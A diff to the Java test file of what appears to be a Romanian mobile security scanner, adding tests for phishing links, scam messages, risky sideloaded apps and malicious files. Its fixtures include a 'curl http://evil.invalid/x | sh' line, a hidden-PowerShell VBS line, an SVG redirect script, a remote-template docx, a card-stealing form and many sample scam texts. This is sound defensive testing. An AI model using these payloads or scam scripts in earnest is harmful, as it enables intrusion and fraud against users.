@@ -50,6 +50,10 @@ public final class KiraTests {
         auditFixes(new File(args[1]));
         archives280(assets, new File(args[1]));
         cases280(assets);
+        links290();
+        messages290();
+        apps290(assets);
+        files290(assets);
 
         System.out.println();
         System.out.println(passed + " teste trecute, " + failed + " picate.");
@@ -397,6 +401,7 @@ public final class KiraTests {
             public Verdict scanApk(File apk, String name) { return null; }
             public File tempDir() { return tmp; }
             public boolean cancelled() { return false; }
+            public Verdict link(String url) { return la.analyze(url, false); }
         });
     }
 
@@ -423,6 +428,7 @@ public final class KiraTests {
             a.scanArchive(f, open, name, v, new ContentAnalyzer.ZipState());
             f.delete();
         }
+        if (FileClues.wants(name, head, head.length)) a.applyClues(name, data, data.length, null, v);
         String fmt = ContentAnalyzer.unsupportedArchive(head, head.length);
         if (fmt != null) v.incomplete(Verdict.Status.PARTIAL, "arhivă " + fmt);
         return v;
@@ -1263,6 +1269,155 @@ public final class KiraTests {
         String db = new String(java.nio.file.Files.readAllBytes(new File(root, "app/src/main/java/com/kira/mobile/KiraDatabase.java").toPath()), StandardCharsets.UTF_8);
         check(!java.util.regex.Pattern.compile("rawQuery\\(\"[^\"]*\"\\s*\\+").matcher(db).find() && !db.contains("FROM \" +"),
             "2.7.1: nicio interogare SQL lipită din bucăți de text");
+    }
+
+    // ------------------------------------------------------------------ 2.9.0: what the scan trial of 2.8.0 missed or accused wrongly
+
+    static void links290() {
+        for (String ok : new String[]{"https://mail.yahoo.com/", "https://mail.ru/", "https://finance.yahoo.com/quote/AAPL", "https://www.google.co.id/", "https://www.google.com.tw/search?q=a",
+            "https://www.amazon.ca/dp/B0", "https://astro.build/", "https://www.digi.ro/", "https://www.vinted.ro/", "https://www.erovinieta.ro/"})
+            notThreat(ok, "2.9.0: site adevărat, nu imitație: " + ok);
+        for (String bad : new String[]{"https://mybcr-george.com/", "https://digi-factura.top/plata", "https://dpd-livrare.info/taxa", "https://vinted-plata.shop/", "https://erovinieta-amenda.com/plata",
+            "https://bt-verificare.pages.dev/login", "https://ledger-recovery.com/seed"})
+            threat(bad, "2.9.0: imitație prinsă: " + bad);
+        check(!la.analyze("https://my-blog.pages.dev/", false).isThreat(), "2.9.0: pagină obișnuită pe pages.dev: doar Atenție");
+        check("fancourier".equals(LinkAnalyzer.brandNamed("FAN Courier - plata")) && LinkAnalyzer.brandNamed("Rețete de iarnă") == null, "2.9.0: marca din titlul unei pagini");
+        check(LinkAnalyzer.belongsTo("secure.bcr.ro", "bcr") && !LinkAnalyzer.belongsTo("bcr.ro.evil.top", "bcr"), "2.9.0: adresa aparține sau nu mărcii");
+        check(LinkAnalyzer.extractUrls("Am pus Kira-2.9.0.apk și tabel.xlsx pe card").isEmpty(), "2.9.0: un nume de fișier nu este un link");
+    }
+
+    static Verdict message(String t) { return la.analyzeMessage(t, LinkAnalyzer.extractUrls(t).size()); }
+
+    static void messages290() {
+        String[] bad = {
+            "Comanda ta de Craciun a fost retinuta. Achita taxa de 4,99 lei: https://comanda-craciun.top/plata",
+            "Comanda ta de Crăciun a fost reținută. Achită 4,99 lei: https://comanda-craciun.top",
+            "Mama, mi-am scapat telefonul in apa, asta e numarul meu temporar. Poti sa achiti tu pentru mine o factura de 1.850 lei?",
+            "Oferim 300 euro pe luna daca ne lasi sa folosim contul tau bancar pentru incasari.",
+            "Buna, aici directorul Popescu. Sunt intr-o sedinta, nu pot vorbi. Fa un transfer de 23.500 lei, iti trimit IBAN-ul.",
+            "Ti-am spart telefonul si am filmarea cu tine. Ai 48 de ore sa trimiti 1000 euro in Bitcoin.",
+            "Un remediu simplu vindeca diabetul in 7 zile. Comanda azi cu 90% reducere.",
+            "yo bro i accidentally reported your steam account, contact steam admin on discord to not get banned",
+            "Apartamentul e disponibil, dar eu sunt in Anglia. Trimiteti garantia de 400 euro si va trimit cheile prin curier.",
+            "Oferim gratuit catelusi Husky. Platiti doar transportul 250 lei in avans.",
+            "Credit aprobat 50.000 lei fara verificare. Achitati doar 300 lei comision de analiza.",
+            "Te-am adaugat in grupul nostru VIP de semnale. Depune minim 500 USDT ca sa incepi.",
+            "Va invitam cu drag la nunta noastra! Descarcati invitatia: Invitatie_Nunta.apk",
+            "Va ajutam sa va recuperati banii pierduti. Instalati AnyDesk si dictati-ne numarul care apare."};
+        for (String t : bad) check(message(t).isThreat(), "2.9.0 înșelătorie prinsă: " + t);
+        String[] attention = {
+            "Ti-am trimis din greseala 700 lei pe Revolut, te rog trimite-i inapoi pe acest cont",
+            "Va informam ca ne-am schimbat contul bancar. Va rugam sa achitati factura 1182 in noul IBAN: RO12BREL0002003456789000.",
+            "Revolut: O plata de 1.249,00 EUR catre Binance este in asteptare. Daca nu o recunosti suna la 0312294410",
+            "Hi, is this Jessica from the golf club? Oh sorry, wrong number! You seem kind, where are you from?",
+            "Vand 2 bilete Untold la jumatate de pret, trimit prin email dupa ce faceti plata pe Revolut."};
+        for (String t : attention) check(message(t).level != Verdict.Level.CLEAN, "2.9.0 mesaj cu semn de întrebare: cel puțin Atenție: " + t);
+        String[] good = {
+            "Atentie la fraude! BRD nu va suna niciodata pentru a va cere sa mutati banii intr-un cont sigur. Inchideti si sunati la 021 302 6161.",
+            "Bitcoin a crescut cu 4% in ultimele 24 de ore si a ajuns la 98.000 de dolari, potrivit CoinGecko.",
+            "Mi-am spart telefonul, vin sa il repar maine la service, ajung dupa 5.",
+            "Comanda ta nr. 77812 a fost predata curierului si ajunge maine intre 10 si 14. Plata la livrare: 129,99 lei.",
+            "Ti-am trimis 200 lei pe Revolut pentru cina de aseara. Multumesc!",
+            "Sunt directorul scolii, va astept la sedinta cu parintii joi la 18:00.",
+            "Am filmarea de la nunta, ti-o trimit pe stick duminica cand ne vedem.",
+            "Tratamentul pentru diabet se elibereaza lunar de la farmacie, cu reteta de la medicul de familie, valabila 30 de zile.",
+            "Dam spre adoptie 3 catelusi, se pot vedea in Cluj, in cartierul Marasti. Fara nicio taxa."};
+        for (String t : good) check(message(t).level == Verdict.Level.CLEAN, "2.9.0 mesaj normal, curat: " + t);
+        check(!message("Salut tuturor, mi-am schimbat numarul, acesta e noul meu numar. Va pup, Andreea").isThreat(), "2.9.0: anunțul unui număr nou nu e înșelătorie");
+        check(!message("[GitHub] A new SSH key was added to your account. If you believe this key was added in error, remove it at https://github.com/settings/keys").isThreat(), "2.9.0: e-mailul GitHub despre o cheie nouă nu e înșelătorie");
+    }
+
+    static SideloadRisk.Facts facts(String label) { SideloadRisk.Facts f = new SideloadRisk.Facts(); f.label = label; f.internet = true; return f; }
+    static boolean suspicious(SideloadRisk.Facts f) { for (SideloadRisk.Finding x : SideloadRisk.judge(f)) if (x.suspicious) return true; return false; }
+
+    static void apps290(File assets) throws Exception {
+        SideloadRisk.Facts f = facts("Poșta Română Colet"); f.smsRead = true;
+        check(suspicious(f), "2.9.0: aplicație „de curierat” care citește SMS: Suspect");
+        f.genuine = true;
+        check(SideloadRisk.judge(f).isEmpty(), "2.9.0: aceeași aplicație, semnată de firma adevărată: nimic");
+        f = facts("Family Sync"); f.smsRead = f.calls = f.location = f.hidden = true;
+        check(suspicious(f), "2.9.0: aplicație ascunsă care citește SMS, apeluri și locația: Suspect");
+        f = facts("Backup SMS"); f.smsRead = true;
+        check(!suspicious(f) && !SideloadRisk.judge(f).isEmpty(), "2.9.0: backup de SMS: doar Atenție");
+        f = facts("Mesaje"); f.smsRead = f.smsSend = f.smsApp = true;
+        check(SideloadRisk.judge(f).isEmpty(), "2.9.0: aplicația de SMS a telefonului: nimic");
+        f = facts("Protecție Card"); f.cardEmulation = true;
+        check(suspicious(f), "2.9.0: „Protecție Card” care se poartă ca un card NFC: Suspect");
+        f = facts("Suport Bancar"); f.redirectCalls = true;
+        check(suspicious(f), "2.9.0: aplicație „de bancă” care poate redirecționa apelurile: Suspect");
+        check(SideloadRisk.costume("Calculator") == null && SideloadRisk.costume("Ingrediente") == null, "2.9.0: nume obișnuite nu sunt un costum");
+
+        KnownApps ka;
+        try (InputStream in = new FileInputStream(new File(assets, "lists/known_apps.txt"))) { ka = new KnownApps(in); }
+        java.util.List<String> mine = java.util.Collections.singletonList("00");
+        for (String n : new String[]{"BT Pay Reactivare", "BCR Plata Colet", "Revolut Card Validare"})
+            check(ka.check("com.a.b", n, mine).impostor(), "2.9.0: nume imitat cu un cuvânt în plus: " + n);
+        KnownApps.Result curs = ka.check("com.curs.valutar", "Curs BCR Euro", mine);
+        check(curs.kind == KnownApps.Kind.MENTIONS, "2.9.0: „Curs BCR Euro” doar menționează banca: Atenție, nu Suspect");
+        for (String n : new String[]{"Ingrediente", "Revolta Istoriei", "Calculator simplu"})
+            check(ka.check("com.a.b", n, mine).kind == KnownApps.Kind.NONE, "2.9.0: nume care doar seamănă: nimic (" + n + ")");
+    }
+
+    static byte[] tar(String name, byte[] data) {
+        byte[] out = new byte[512 + (data.length + 511) / 512 * 512 + 1024];
+        byte[] n = name.getBytes(StandardCharsets.UTF_8);
+        System.arraycopy(n, 0, out, 0, n.length);
+        byte[] size = String.format("%011o", data.length).getBytes(StandardCharsets.US_ASCII);
+        System.arraycopy(size, 0, out, 124, size.length);
+        out[156] = '0';
+        System.arraycopy("ustar".getBytes(StandardCharsets.US_ASCII), 0, out, 257, 5);
+        System.arraycopy(data, 0, out, 512, data.length);
+        return out;
+    }
+
+    static byte[] gz(byte[] data) throws Exception {
+        java.io.ByteArrayOutputStream b = new java.io.ByteArrayOutputStream();
+        try (java.util.zip.GZIPOutputStream z = new java.util.zip.GZIPOutputStream(b)) { z.write(data); }
+        return b.toByteArray();
+    }
+
+    static Verdict file(ContentAnalyzer a, File assets, String name, String text) throws Exception { return scanBytes(a, assets, name, text.getBytes(StandardCharsets.UTF_8)); }
+
+    static void files290(File assets) throws Exception {
+        ContentAnalyzer a = analyzer(assets);
+        byte[] eicar = ContentAnalyzer.EICAR.getBytes(StandardCharsets.US_ASCII);
+        check(scanBytes(a, assets, "x.tar", tar("eicar.com", eicar)).level == Verdict.Level.MALWARE, "2.9.0: TAR deschis");
+        check(scanBytes(a, assets, "x.gz", gz(eicar)).level == Verdict.Level.MALWARE, "2.9.0: GZIP deschis");
+        check(scanBytes(a, assets, "x.tar.gz", gz(tar("a/eicar.com", eicar))).level == Verdict.Level.MALWARE, "2.9.0: TAR.GZ deschis");
+        Verdict plain = scanBytes(a, assets, "ok.tar.gz", gz(tar("a/note.txt", "salut".getBytes(StandardCharsets.UTF_8))));
+        check(plain.level == Verdict.Level.CLEAN && plain.status == Verdict.Status.FULL, "2.9.0: TAR.GZ curat este Curat, nu parțial");
+        byte[] cut = gz(tar("a/note.txt", new byte[5000]));
+        check(scanBytes(a, assets, "rupt.tar.gz", java.util.Arrays.copyOf(cut, cut.length - 30)).status != Verdict.Status.FULL, "2.9.0: TAR.GZ rupt nu este declarat verificat complet");
+
+        String phish = "https://bancatransilvania-login.com/verify";
+        check(file(a, assets, "oferta.url", "[InternetShortcut]\r\nURL=" + phish + "\r\n").isThreat(), "2.9.0: link fals în .url");
+        check(file(a, assets, "inv.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:https://bancatransilvania-\r\n login.com/verify\r\nEND:VCALENDAR").isThreat(), "2.9.0: link fals în invitație (rând rupt)");
+        String b64 = java.util.Base64.getEncoder().encodeToString(("Confirmati: " + phish).getBytes(StandardCharsets.UTF_8));
+        check(file(a, assets, "m.eml", "Subject: a\r\nContent-Transfer-Encoding: base64\r\n\r\n" + b64 + "\r\n").isThreat(), "2.9.0: link fals în e-mail base64");
+        check(file(a, assets, "f.pdf", "%PDF-1.5\n1 0 obj<</S/URI/URI(" + phish + ")>>endobj\n").isThreat(), "2.9.0: link fals în PDF");
+        java.util.zip.Deflater d = new java.util.zip.Deflater(); d.setInput(("<</S/URI/URI(" + phish + ")>>").getBytes(StandardCharsets.US_ASCII)); d.finish();
+        byte[] packed = new byte[500]; int pn = d.deflate(packed);
+        java.io.ByteArrayOutputStream pdf = new java.io.ByteArrayOutputStream();
+        pdf.write("%PDF-1.5\n1 0 obj<</Type/ObjStm/Filter/FlateDecode>>stream\n".getBytes(StandardCharsets.US_ASCII)); pdf.write(packed, 0, pn); pdf.write("\nendstream endobj".getBytes(StandardCharsets.US_ASCII));
+        check(scanBytes(a, assets, "f2.pdf", pdf.toByteArray()).isThreat(), "2.9.0: link fals în partea comprimată a unui PDF");
+        check(!file(a, assets, "ok.pdf", "%PDF-1.5\n1 0 obj<</S/URI/URI(https://www.bcr.ro/)>>endobj\n").isThreat(), "2.9.0: PDF cu link adevărat: nesemnalat");
+
+        String rel = "<Relationships><Relationship Type=\"http://schemas/attachedTemplate\" Target=\"http://evil.invalid/t.dotm\" TargetMode=\"External\"/></Relationships>";
+        check(scanBytes(a, assets, "o.docx", zip("word/document.xml", "<w/>", "word/_rels/settings.xml.rels", rel)).isThreat(), "2.9.0: docx care aduce un șablon de pe internet");
+        check(!scanBytes(a, assets, "o.docx", zip("word/document.xml", "<w/>", "word/_rels/document.xml.rels", "<Relationships><Relationship Type=\"http://schemas/hyperlink\" Target=\"https://www.bcr.ro/\" TargetMode=\"External\"/></Relationships>")).isThreat(), "2.9.0: docx cu link adevărat: nesemnalat");
+
+        String form = "Numărul cardului<input name=cc>Cod CVC<input name=cvc></form>";
+        check(file(a, assets, "fan.html", "<title>FAN Courier plata</title><form action='https://evil.invalid/p'>" + form).isThreat(), "2.9.0: pagină falsă de curier, fără câmp de parolă");
+        check(!file(a, assets, "magazin.html", "<title>Plata comanda</title><form action='https://secure.netopia-payments.com/x'>" + form + "<form>Login<input type=\"password\"></form>").isThreat(), "2.9.0: magazin cu plată prin Netopia: nu e Suspect");
+        check(!file(a, assets, "articol.html", "<title>Cum alegi un card</title><p>Nu da nimănui codul CVV sau numărul de card.</p>").isThreat(), "2.9.0: articol despre carduri: nesemnalat");
+        check(file(a, assets, "d.html", "<script>var x=new Blob([atob('SU5F')]);l.download=\"Factura.iso\";</script>").isThreat(), "2.9.0: pagină care fabrică un fișier");
+        check(file(a, assets, "p.svg", "<svg><script>location='https://evil.invalid/'</script></svg>").isThreat() && !file(a, assets, "p.svg", "<svg><path d='M0 0'/></svg>").isThreat(), "2.9.0: SVG cu script");
+        check(file(a, assets, "u.sh", "#!/bin/sh\ncurl -s http://evil.invalid/x | sh\n").isThreat() && !file(a, assets, "u.sh", "#!/bin/sh\ncurl -O https://nodejs.org/a.tgz\n").isThreat(), "2.9.0: script curl | sh");
+        check(file(a, assets, "f.vbs", "Set o=CreateObject(\"WScript.Shell\")\no.Run \"powershell -w hidden\"").isThreat(), "2.9.0: script Windows ascuns");
+        check(!file(a, assets, "lib.js", "var x=window.XMLHttpRequest?new XMLHttpRequest():new ActiveXObject('Microsoft.XMLHTTP');").isThreat(), "2.9.0: bibliotecă JavaScript obișnuită: nesemnalată");
+        check(FileClues.name("factura\u202egpj.exe").level == Verdict.Level.SUSPICIOUS && FileClues.name("factură 2026.pdf") == null, "2.9.0: nume întors cu semn invizibil");
+        YaraLite y = new YaraLite("rule Bad { strings: $a = \"\\xZZ\" condition: $a }\nrule Good { strings: $a = \"ok\" condition: $a }");
+        check(y.size() == 1 && y.errors.size() == 1, "2.9.0: o regulă YARA cu \\x greșit nu le oprește pe celelalte");
     }
 
     static void check(boolean ok, String name) {
